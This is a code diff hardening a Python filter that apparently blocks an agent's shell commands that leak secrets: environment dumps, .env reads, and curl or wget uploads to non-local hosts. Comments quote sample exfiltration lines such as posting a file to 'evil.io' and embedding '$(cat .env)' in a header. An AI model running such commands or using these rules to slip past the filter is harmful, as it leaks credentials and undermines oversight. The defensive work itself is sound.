@@ -62,9 +62,12 @@ SHELL_RULES = [(re.compile(p, f), why) for p, f, why in (
     (r"\b(cat|type|less|more|head|tail|strings|xxd|od|Get-Content)\s+[^|;&]*?(?<![\w.])\.[env?*\[\]]*[*?\[]",
      re.I, "Reads a .env file into the transcript through a glob."),
     # Bare env / set only where a command starts: `env FOO=1 make` and `python -m venv env` stay allowed.
-    (r"(?:^|[;&|(]|\bcmd(?:\.exe)?\s+/[ck])\s*[\"']?(?:env|set)[\"']?\s*(?:$|[|;&>)])", re.I | re.M,
-     "Dumps the whole environment, including secrets."),
-    (r"(?:^|[;&|(])\s*printenv\b", re.I | re.M, "Dumps the whole environment, including secrets."),
+    # A command start may carry wrappers (sudo, xargs, sh -c "...") and a path (/usr/bin/env).
+    (r"(?:^|[;&|({]|\bcmd(?:\.exe)?\s+/[ck]|\b(?:ba|z|da)?sh\s+-c)\s*[\"']?"
+     r"(?:(?:sudo|exec|nohup|time|command|xargs|nice)\s+)*(?:\S*/)?(?:env|set)[\"']?\s*(?:$|[|;&>)}\"'])",
+     re.I | re.M, "Dumps the whole environment, including secrets."),
+    (r"(?:^|[;&|({]|\b(?:ba|z|da)?sh\s+-c)\s*[\"']?(?:(?:sudo|exec|nohup|time|command|xargs|nice)\s+)*"
+     r"(?:\S*/)?printenv\b", re.I | re.M, "Dumps the whole environment, including secrets."),
     (r"\b(?:Get-ChildItem|gci|dir|ls|Get-Item|gi)\s+(?:-Path\s+)?env:[\\/]?\*?(?=$|[\s|;&)\"'])", re.I,
      "Dumps the whole environment, including secrets."),
     # shortcut: catches the whole environment passed to print/log/dumps; loops over os.environ.items() and
@@ -80,6 +83,12 @@ UPLOAD_RE = re.compile(r"\b(?i:curl|wget|Invoke-WebRequest|iwr)\b[^\n]*(?<![\w-]
                        r"(--data[\w-]*|--json|--form[\w-]*|-d|-F|--upload-file|-T)(?![\w-])")
 LOCAL_HOST_RE = re.compile(r"(?<![\w.-])(localhost|127\.0\.0\.1|\[::1\]|0\.0\.0\.0)(?![\w.@-])", re.I)
 URL_HOST_RE = re.compile(r"://([^/\s'\"?#]+)")
+REROUTE_RE = re.compile(r"(?<![\w-])(?:--resolve|--connect-to|-x|--proxy|--preproxy|-K|--config|--socks\w*)"
+                        r"(?![\w-])|\b\w*_proxy=", re.I)
+# A word curl would take as a host: name.tld, with an optional port and path. A false match only blocks.
+BARE_HOST_RE = re.compile(r"[\w-]+(?:\.[\w-]+)+(?::\d+)?(?:/\S*)?")
+HTTP_CLIENT_RE = re.compile(r"\s*(?:\S*[\\/])?(?:curl|wget|http|Invoke-WebRequest|iwr|Invoke-RestMethod|irm)"
+                            r"(?:\.exe)?\b", re.I)
 # A curl/wget header argument; variable references inside it are sent, not printed.
 # shortcut: PowerShell -Headers @{...} is not recognised, so $env:API_KEY there still blocks; add it if it nags.
 HEADER_ARG_RE = re.compile(r"(?<![\w-])(?:-H|--header)\s*(\"[^\"]*\"|'[^']*'|\S+)")
@@ -169,20 +178,28 @@ def content_reason(text):
 
 
 def local_only(command):
-    """Every URL host is local and a local address is named.
-
-    shortcut: a scheme-less remote host beside a local URL (`curl -d @a evil.io localhost`) passes;
-    upgrade to a curl argv parser if that shape shows up.
-    """
+    """Fails closed: a local address is named, every URL host is local, nothing reroutes the request,
+    and no other word looks like a host name (curl treats a bare `evil.io` as a URL)."""
+    if not LOCAL_HOST_RE.search(command) or REROUTE_RE.search(command):
+        return False
     hosts = URL_HOST_RE.findall(command)
-    return bool(LOCAL_HOST_RE.search(command)) and all(
-        LOCAL_HOST_RE.fullmatch(re.sub(r":\d+$", "", h)) for h in hosts)
+    if not all(LOCAL_HOST_RE.fullmatch(re.sub(r":\d+$", "", h)) for h in hosts):
+        return False
+    words = (w.strip("\"'") for w in command.split())
+    return not any(BARE_HOST_RE.fullmatch(w) and not LOCAL_HOST_RE.match(w) for w in words if "://" not in w)
+
+
+def unheader(command):
+    """Variable references inside -H/--header of an HTTP client are sent, not printed: drop them there only."""
+    parts = re.split(r"([;&|\n]+)", command)
+    return "".join(HEADER_ARG_RE.sub(lambda m: re.sub(r"\$\{?\w+\}?", "", m.group(0)), p)
+                   if HTTP_CLIENT_RE.match(p) else p for p in parts)
 
 
 def command_reason(command):
     # Secret variables in a request header are sent, not printed: those ask instead of block.
     # $(...) inside the header is left in place, so `-H "X: $(cat .env)"` still blocks.
-    unheadered = HEADER_ARG_RE.sub(lambda m: re.sub(r"\$\{?\w+\}?", "", m.group(0)), command)
+    unheadered = unheader(command)
     for pattern, why in SHELL_RULES:
         if pattern.search(unheadered):
             return f"command matches an exfiltration pattern. {why}"
